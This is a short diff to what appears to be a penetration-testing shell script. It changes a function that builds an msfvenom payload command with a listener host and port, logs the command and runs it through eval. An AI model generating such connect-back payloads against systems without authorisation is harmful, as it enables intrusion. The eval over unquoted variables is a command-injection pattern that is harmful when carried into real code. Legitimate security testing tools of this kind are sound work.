@@ -72,7 +72,9 @@ prepare_msfvenom() {
 
 generate_msfvenom_payload() {
     prepare_msfvenom
-    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f $payload_format -o $payload_output >> $trail_log
+    local command="msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f $payload_format -o $payload_output"
+    echo "Executing command: $command" >> $trail_log
+    eval $command >> $trail_log
 }
 
 create_msfvenom_csharp() {
